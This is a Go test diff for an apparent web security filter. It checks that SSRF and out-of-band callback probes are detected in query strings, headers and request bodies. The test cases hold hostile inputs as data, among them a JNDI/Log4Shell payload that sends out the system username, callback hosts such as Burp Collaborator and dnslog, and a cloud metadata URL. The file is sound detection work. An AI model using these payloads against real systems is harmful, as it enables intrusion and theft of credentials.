@@ -534,3 +534,224 @@ decoys:
 	must.Equal(HTTPActionImmediate, bodyDecS2.Action)
 	is.Contains(string(bodyDecS2.Immediate.Body), "PREV-")
 }
+
+func TestSSRFProbeHeaderAndQueryOOBDetection(t *testing.T) {
+	t.Parallel()
+	is := assert.New(t)
+	must := require.New(t)
+
+	const campaignPrefix = "c1a2b3c4d5e6f7g8h9i0"
+	const oastHost = campaignPrefix + "1234567890abc.oast.pro"
+	const oastLiveHost = campaignPrefix + "abcdef0123456.oast.live"
+	const oastSiteHost = campaignPrefix + "9988776655443.oast.site"
+
+	const polYAML = `
+name: ssrf-header-query-oob-test
+hosts: ["portal.example.test"]
+session:
+  cookie_name: sid
+  hash_salt: 0123456789abcdef0123456789abcdef
+scanner_allowlist:
+  cidrs: ["203.0.113.50/32"]
+routing:
+  static_prefixes: ["/static/"]
+  protected_writes:
+    - method: POST
+      path: /api/webhooks/fetch
+      action: webhook_fetch
+      require_form_render: false
+`
+	pol := loadPolicyFromTempYAML(t, t.TempDir(), polYAML)
+
+	// 1. Bare & encoded OAST callbacks in GET query strings and non-Host headers (strictly observe-only).
+	cases := []struct {
+		name         string
+		path         string
+		headers      map[string]string
+		wantHit      bool
+		wantSurface  string
+		wantTarget   string
+		wantCampaign string
+	}{
+		{
+			name:         "bare Interactsh host in query string",
+			path:         "/search?cb=" + oastHost + "&q=test",
+			headers:      map[string]string{"user-agent": "curl/8.7.1"},
+			wantHit:      true,
+			wantSurface:  "query",
+			wantTarget:   oastHost,
+			wantCampaign: campaignPrefix + "*.oast.pro",
+		},
+		{
+			name:        "percent-encoded URL in query without hex prefix bleed",
+			path:        "/search?url=http%3A%2F%2Fprobe.oastify.com%2Fhit",
+			headers:     map[string]string{"user-agent": "curl/8.7.1"},
+			wantHit:     true,
+			wantSurface: "query",
+			wantTarget:  "probe.oastify.com",
+		},
+		{
+			name:        "double-encoded bare dnslog alongside malformed percent",
+			path:        "/search?pct=100%&cb=probe%252ednslog%252ecn",
+			headers:     map[string]string{"user-agent": "curl/8.7.1"},
+			wantHit:     true,
+			wantSurface: "query",
+			wantTarget:  "probe.dnslog.cn",
+		},
+		{
+			name:         "JNDI payload in User-Agent header",
+			path:         "/dashboard",
+			headers:      map[string]string{"user-agent": "${jndi:ldap://${sys:user.name}." + oastLiveHost + "/a}"},
+			wantHit:      true,
+			wantSurface:  "header",
+			wantTarget:   oastLiveHost,
+			wantCampaign: campaignPrefix + "*.oast.live",
+		},
+		{
+			name:        "bare Burp Collaborator in X-Forwarded-Host header",
+			path:        "/dashboard",
+			headers:     map[string]string{"user-agent": "curl/8.7.1", "x-forwarded-host": "sub123.burpcollaborator.net"},
+			wantHit:     true,
+			wantSurface: "header",
+			wantTarget:  "sub123.burpcollaborator.net",
+		},
+		{
+			name:        "ceye callback in Referer header",
+			path:        "/dashboard",
+			headers:     map[string]string{"user-agent": "curl/8.7.1", "referer": "https://check.ceye.io/ref"},
+			wantHit:     true,
+			wantSurface: "header",
+			wantTarget:  "check.ceye.io",
+		},
+		{
+			name:         "campaign-bearing header hit preferred over non-campaign query hit",
+			path:         "/search?cb=probe.burpcollaborator.net",
+			headers:      map[string]string{"user-agent": "curl/8.7.1", "x-callback": oastSiteHost},
+			wantHit:      true,
+			wantSurface:  "header",
+			wantTarget:   oastSiteHost,
+			wantCampaign: campaignPrefix + "*.oast.site",
+		},
+		{
+			name:    "Host header excluded",
+			path:    "/dashboard",
+			headers: map[string]string{"host": oastHost, "user-agent": "curl/8.7.1"},
+			wantHit: false,
+		},
+		{
+			name:    "Cookie header excluded",
+			path:    "/dashboard",
+			headers: map[string]string{"cookie": "sid=" + oastHost, "user-agent": "curl/8.7.1"},
+			wantHit: false,
+		},
+		{
+			name:    "bare root domain without subdomain ignored",
+			path:    "/search?ref=https://oast.pro/docs&alt=.oast.pro",
+			headers: map[string]string{"user-agent": "curl/8.7.1", "referer": "https://oast.pro/"},
+			wantHit: false,
+		},
+		{
+			name:    "parent-domain and suffix-prefix collisions ignored",
+			path:    "/search?a=sub.oast.pro.example.com&b=sub.oast.proxy.example.com",
+			headers: map[string]string{"user-agent": "curl/8.7.1"},
+			wantHit: false,
+		},
+	}
+
+	for i, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			srv := NewServer(pol, nil, Options{Mode: ModeBlock})
+			t.Cleanup(func() { _ = srv.Close() })
+			rc, dec := srv.EvaluateHTTPHeadersWithOptions(
+				http.MethodGet,
+				tc.path,
+				tc.headers,
+				true,
+				HTTPRequestOptions{ClientIP: fmt.Sprintf("198.51.100.%d", 10+i), ClientIPResolved: true},
+			)
+			// Observe-only: never blocks even in ModeBlock.
+			is.Equal(HTTPActionContinue, dec.Action)
+			is.Equal(tc.wantHit, rc.SSRFSuspicious)
+			if tc.wantHit {
+				is.True(rc.SSRFObserveOnly)
+				is.Equal("oob_callback", rc.SSRFReason)
+				is.Equal(tc.wantSurface, rc.SSRFSurface)
+				is.Equal(tc.wantTarget, rc.SSRFTarget)
+				is.Equal(tc.wantCampaign, rc.SSRFCampaign)
+				is.False(rc.ReconConfirmed)
+				is.False(rc.HasEnforcedCanaryIPTaint())
+				is.Equal(1, signalMetricCount(t, srv, "ssrf_probe"))
+			} else {
+				is.Equal(0, signalMetricCount(t, srv, "ssrf_probe"))
+			}
+		})
+	}
+
+	// 2. Empty-body POST on protected route with query OOB increments metric once (no double-count).
+	srvEmpty := NewServer(pol, nil, Options{Mode: ModeBlock})
+	t.Cleanup(func() { _ = srvEmpty.Close() })
+	rcEmpty, decEmpty := srvEmpty.EvaluateHTTPHeadersWithOptions(
+		http.MethodPost,
+		"/api/webhooks/fetch?cb="+oastHost,
+		map[string]string{"cookie": "sid=empty-oob", "user-agent": "curl/8.7.1"},
+		true,
+		HTTPRequestOptions{ClientIP: "198.51.100.81", ClientIPResolved: true},
+	)
+	is.Equal(HTTPActionContinue, decEmpty.Action)
+	is.True(rcEmpty.SSRFSuspicious)
+	is.True(rcEmpty.SSRFObserveOnly)
+	is.Equal("query", rcEmpty.SSRFSurface)
+	is.Equal(1, signalMetricCount(t, srvEmpty, "ssrf_probe"))
+
+	// 3. Buffered POST with query OOB + benign JSON body preserves header OOB without double-counting.
+	srvBenignBody := NewServer(pol, nil, Options{Mode: ModeBlock})
+	t.Cleanup(func() { _ = srvBenignBody.Close() })
+	rcBenign, decBenign := srvBenignBody.EvaluateHTTPHeadersWithOptions(
+		http.MethodPost,
+		"/api/webhooks/fetch?cb="+oastHost,
+		map[string]string{"cookie": "sid=benign-body-oob", "content-type": "application/json", "user-agent": "curl/8.7.1"},
+		false,
+		HTTPRequestOptions{ClientIP: "198.51.100.82", ClientIPResolved: true},
+	)
+	must.True(decBenign.BufferBody)
+	bodyDecBenign := srvBenignBody.EvaluateHTTPBody(rcBenign, []byte(`{"url":"https://example.com/ok"}`), false)
+	is.Equal(HTTPActionContinue, bodyDecBenign.Action)
+	is.True(rcBenign.SSRFSuspicious)
+	is.True(rcBenign.SSRFObserveOnly)
+	is.Equal("query", rcBenign.SSRFSurface)
+	is.Equal(1, signalMetricCount(t, srvBenignBody, "ssrf_probe"))
+
+	// 4. Buffered POST with query OOB + enforced IMDS body upgrades to enforced block without double-counting.
+	srvUpgrade := NewServer(pol, nil, Options{Mode: ModeBlock})
+	t.Cleanup(func() { _ = srvUpgrade.Close() })
+	rcUp, decUp := srvUpgrade.EvaluateHTTPHeadersWithOptions(
+		http.MethodPost,
+		"/api/webhooks/fetch?cb="+oastHost,
+		map[string]string{"cookie": "sid=upgrade-oob", "content-type": "application/json", "user-agent": "curl/8.7.1"},
+		false,
+		HTTPRequestOptions{ClientIP: "198.51.100.83", ClientIPResolved: true},
+	)
+	must.True(decUp.BufferBody)
+	bodyDecUp := srvUpgrade.EvaluateHTTPBody(rcUp, []byte(`{"url":"http://169.254.169.254/latest/meta-data/"}`), false)
+	must.Equal(HTTPActionImmediate, bodyDecUp.Action)
+	is.Equal(http.StatusForbidden, bodyDecUp.Immediate.StatusCode)
+	is.Equal("cloud_metadata_ip", rcUp.SSRFReason)
+	is.Equal("body", rcUp.SSRFSurface)
+	is.False(rcUp.SSRFObserveOnly)
+	is.True(rcUp.HasEnforcedCanaryIPTaint())
+	is.Equal(1, signalMetricCount(t, srvUpgrade, "ssrf_probe"))
+
+	// 5. Allowlisted scanner bypasses header/query OOB cleanly.
+	srvScanner := NewServer(pol, nil, Options{Mode: ModeBlock})
+	t.Cleanup(func() { _ = srvScanner.Close() })
+	rcScan, _ := srvScanner.EvaluateHTTPHeadersWithOptions(
+		http.MethodGet,
+		"/search?cb="+oastHost,
+		map[string]string{"user-agent": "QualysGuard/1.0"},
+		true,
+		HTTPRequestOptions{ClientIP: "203.0.113.50", ClientIPResolved: true, VerifiedClientIP: "203.0.113.50", VerifiedClientIPSet: true},
+	)
+	is.True(rcScan.ScannerAllowlisted)
+	is.False(rcScan.SSRFSuspicious)
+	is.Equal(0, signalMetricCount(t, srvScanner, "ssrf_probe"))
+}
